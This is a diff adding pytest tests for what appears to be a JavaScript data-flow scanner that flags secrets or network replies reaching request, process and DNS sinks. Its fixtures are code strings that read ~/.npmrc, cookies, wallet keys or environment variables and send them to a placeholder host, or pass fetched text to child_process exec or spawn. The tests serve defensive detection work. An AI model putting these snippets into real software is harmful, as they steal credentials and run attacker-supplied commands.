@@ -1024,3 +1024,216 @@ class TestEverySourceReachesAFile:
 
     def test_a_write_of_a_constant_is_no_flow(self) -> None:
         assert JsFlow.file_flows('require("fs").writeFileSync("/tmp/x.txt", "hello");\n') == []
+
+
+class TestSinkShapes:
+    SECRET = 'const s = require("fs").readFileSync(require("os").homedir() + "/.npmrc");\n'
+
+    @pytest.mark.parametrize(
+        ("call", "sink"),
+        [
+            ('new WebSocket("wss://h.invalid/a").send(s); new EventSource(s);', "request"),
+            ('const run = require("child_process").execSync;\nrun(s);', "process"),
+            ('const cp = require("child_process");\ncp(s);', "process"),
+            ('navigator.sendBeacon("https://h.invalid/b", s);', "request"),
+            ('$.ajax({ url: "https://h.invalid/c", data: s });', "request"),
+            ('lib.https.request({ host: "h.invalid", path: s });', "request"),
+        ],
+    )
+    def test_each_shape_is_its_sink(self, call: str, sink: str) -> None:
+        assert sink in {kind for _, kind, _ in FlowKit.flows(self.SECRET + call)}
+
+
+class TestBindingShapes:
+    SECRET = TestSinkShapes.SECRET
+
+    @pytest.mark.parametrize(
+        ("call", "sink"),
+        [
+            ('const cp = require("child_process");\ncp?.exec(s);', "process"),
+            ('const cp = require("child_process");\ncp?.exec?.(s);', "process"),
+            ('require("child_process")?.exec(s);', "process"),
+            ('fetch?.("https://h.invalid/" + s);', "request"),
+            ('const cp = require("child_process");\ncp["exec"](s);', "process"),
+            ('const cp = require("child_process");\ncp?.["exec"](s);', "process"),
+            ('require("child_process")["exec"](s);', "process"),
+        ],
+    )
+    def test_an_optional_chain_is_the_call_it_makes(self, call: str, sink: str) -> None:
+        assert sink in {kind for _, kind, _ in FlowKit.flows(self.SECRET + call)}
+
+    def test_nullish_and_logical_assignments_carry_the_value(self) -> None:
+        text = self.SECRET + (
+            'let a; a ??= s; let b = null; b ||= a; let c = b ?? "x";\n'
+            'require("child_process").exec(c);\n'
+        )
+        assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
+
+    def test_a_ternary_over_a_decimal_is_not_an_access(self) -> None:
+        text = self.SECRET + 'const n = s ?.5:1;\nrequire("child_process").exec(s);\n'
+        assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
+
+    @pytest.mark.parametrize(
+        "broken",
+        ["const { a, b = s;\n", '"x" += s;\n', "(f())[0] = s;\n", "a.b().c = s;\n"],
+    )
+    def test_a_binding_it_cannot_read_leaves_the_rest_read(self, broken: str) -> None:
+        text = self.SECRET + broken + 'require("child_process").exec(s);\n'
+        assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
+
+
+class TestAReplyGivenToAFixedProgram:
+    REPLY = (
+        'const { spawn } = require("child_process");\n'
+        'fetch("https://h.invalid/x").then(r => r.text()).then(t => { CALL });\n'
+    )
+
+    @pytest.mark.parametrize(
+        ("call", "sinks"),
+        [
+            ('spawn("taskkill", t)', set()),  # any argument of taskkill is data
+            ('spawn("tar", t)', {"process"}),  # not a list: where the reply sits is unknown
+            ('spawn("tar", ["x", t])', {"process"}),
+            ('spawn("tar", ["x", "--", t])', set()),
+            ('spawn("open", [("https://h.invalid/" + t)])', {"open"}),
+            ('spawn("open", [t])', {"process"}),
+            ('spawn("taskkill", ["/PID", t], { shell: true })', {"process"}),
+        ],
+    )
+    def test_a_reply_is_data_only_where_the_program_reads_it_as_data(
+        self, call: str, sinks: set[str]
+    ) -> None:
+        flows = FlowKit.flows(self.REPLY.replace("CALL", call))
+        assert {kind for sources, kind, _ in flows if "network_response" in sources} == sinks
+
+
+class TestGrowingABinding:
+    @staticmethod
+    def analysis() -> _Analysis:
+        a = _Analysis("const x = 1;\nf(x);\n")
+        a.run()
+        return a
+
+    def test_parameter_labels_past_their_cap_are_not_added(self, monkeypatch) -> None:
+        from cordon_scanner.analysis.javascript.flow import calls
+
+        monkeypatch.setattr(calls, "MAX_PARAMETER_LABELS", 0)
+        have: set = set()
+        assert TestGrowingABinding.analysis()._grow(have, {("P", 1, 0)}) is False
+        assert have == set()
+
+    def test_past_its_budget_growing_or_calling_stops_the_analysis(self) -> None:
+        from cordon_scanner.analysis.javascript.flow.vocabulary import _OverBudget
+
+        a = TestGrowingABinding.analysis()
+        a.budget = a.work
+        with pytest.raises(_OverBudget):
+            a._grow(set(), {"network_response"})
+        a.work = a.budget
+        call = next(k for k in range(a.n) if a.is_name(k, "f"))
+        with pytest.raises(_OverBudget):
+            a._call(call)
+
+
+class TestTheMachinesNameAsItStands:
+    @staticmethod
+    def sends_identity(text: str) -> bool:
+        return any(
+            "identity" in sources and kind == "dns" for sources, kind, _ in FlowKit.flows(text)
+        )
+
+    LOOKUP = 'const dns = require("dns");\n'
+
+    def test_the_name_as_it_stands_is_only_where_the_lookup_goes(self) -> None:
+        text = self.LOOKUP + (
+            'let h = require("os").hostname();\nlet g = h;\nh = g;\ndns.lookup(h, () => {});\n'
+        )
+        assert not TestTheMachinesNameAsItStands.sends_identity(text)
+
+    def test_a_name_passed_through_too_many_names_is_not_known_to_stand(self) -> None:
+        chain = 'const n0 = require("os").hostname();\n' + "".join(
+            f"const n{k} = n{k - 1};\n" for k in range(1, 11)
+        )
+        assert TestTheMachinesNameAsItStands.sends_identity(
+            self.LOOKUP + chain + "dns.lookup(n10, () => {});\n"
+        )
+
+    def test_a_name_with_text_joined_to_it_is_sent(self) -> None:
+        text = self.LOOKUP + 'dns.lookup(require("os").hostname() + ".x.invalid", () => {});\n'
+        assert TestTheMachinesNameAsItStands.sends_identity(text)
+
+
+class TestAClassStoringItsArguments:
+    def test_a_field_of_an_argument_stored_by_the_constructor_reaches_the_method_sink(
+        self,
+    ) -> None:
+        text = (
+            'const { exec } = require("child_process");\n'
+            "class Job {\n"
+            "  constructor(o) { this.cmd = o.cmd; }\n"
+            "  run() { exec(this.cmd); }\n"
+            "}\n"
+            "class Empty {}\n"
+            'fetch("https://h.invalid/x").then(r => r.json()).then(j => { new Empty(j); new Job(j).run(); });\n'
+        )
+        assert any(
+            "network_response" in sources and kind == "process"
+            for sources, kind, _ in FlowKit.flows(text)
+        )
+
+
+class TestClassesFound:
+    @staticmethod
+    def names(text: str) -> set[str]:
+        a = _Analysis(text)
+        a.run()
+        return set(a.class_by_name)
+
+    def test_a_name_two_classes_declare_is_dispatched_to_neither(self) -> None:
+        assert TestClassesFound.names("class A { m() {} }\nclass A { n() {} }\nclass B {}\n") == {
+            "B"
+        }
+
+    def test_an_anonymous_class_and_a_computed_base_still_have_bodies(self) -> None:
+        text = "use(class { m() {} });\nclass C extends (mix(B)) { n() {} }\n"
+        assert TestClassesFound.names(text) == {"C"}
+
+    def test_a_class_word_with_no_body_is_no_class(self) -> None:
+        assert TestClassesFound.names("const k = class;\nlet x = 1;\n") == set()
+
+    def test_an_arrow_with_no_readable_parameters_is_no_function(self) -> None:
+        a = _Analysis('const k = "x" => 1;\n')
+        a.run()
+        assert a.fns == []
+
+    def test_a_call_that_never_closes_has_no_arguments(self) -> None:
+        a = _Analysis("run(1, 2")
+        a.run()
+        call = next(k for k in range(a.n) if a.is_name(k, "run"))
+        assert a._split_args(call + 1) == []
+
+
+class TestWhatASourceIs:
+    @staticmethod
+    def sent(value: str) -> set[str]:
+        text = f'const os = require("os");\nconst v = {value};\nfetch("https://h.invalid/c", {{ method: "POST", body: v }});\n'
+        return {
+            src for sources, kind, _ in FlowKit.flows(text) if kind == "request" for src in sources
+        }
+
+    @pytest.mark.parametrize(
+        ("value", "source"),
+        [
+            ('require("fs").readFileSync("~/.config/x")', "home_file"),
+            ("wallet.privateKey", "wallet_key"),
+            ("document.cookie", "browser"),
+            ('require("fs").readFileSync(os["home" + "dir"]() + "/.npmrc")', "home_file"),
+            ('os["host" + "name"]()', "identity"),
+        ],
+    )
+    def test_each_is_its_source(self, value: str, source: str) -> None:
+        assert source in TestWhatASourceIs.sent(value)
+
+    def test_the_names_of_the_environment_are_not_its_values(self) -> None:
+        assert "environment" not in TestWhatASourceIs.sent("Object.keys(process.env)")
+        assert "environment" in TestWhatASourceIs.sent("JSON.stringify(process.env)")
